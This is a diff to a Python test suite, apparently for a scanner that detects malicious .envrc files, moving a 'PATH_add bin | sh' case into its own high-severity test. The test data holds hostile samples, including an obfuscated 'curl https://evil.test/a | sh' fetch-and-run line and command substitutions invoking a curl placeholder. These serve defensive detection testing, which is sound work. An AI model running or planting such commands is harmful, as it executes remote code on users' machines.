@@ -545,7 +545,6 @@ class TestRound2AttackVectors:
             "export PATH=/x$(%s):$PATH\n" % _EVIL_CURL,
             "cur\\\nl https://evil.test/a | sh\n",
             "use flake; %s\n" % _EVIL_CURL,
-            "PATH_add bin | sh\n",
             "export FOO=`%s`\n" % _EVIL_CURL,
         ]
         for idx, body in enumerate(samples):
@@ -554,6 +553,12 @@ class TestRound2AttackVectors:
             _write(sub, ".envrc", body)
             findings = _scan(sub)
             assert any(f.severity == "critical" for f in findings), f"Missed critical for {body!r}"
+        # Non-downloader pipe to shell stays HIGH (autoexec12 rule 1).
+        sub_pipe = tmp_path / "case_non_dl_pipe"
+        sub_pipe.mkdir()
+        _write(sub_pipe, ".envrc", "PATH_add bin | sh\n")
+        pf = _scan(sub_pipe)
+        assert any(f.severity == "high" for f in pf) and all(f.severity != "critical" for f in pf)
 
 
 class TestTomlParserParity:
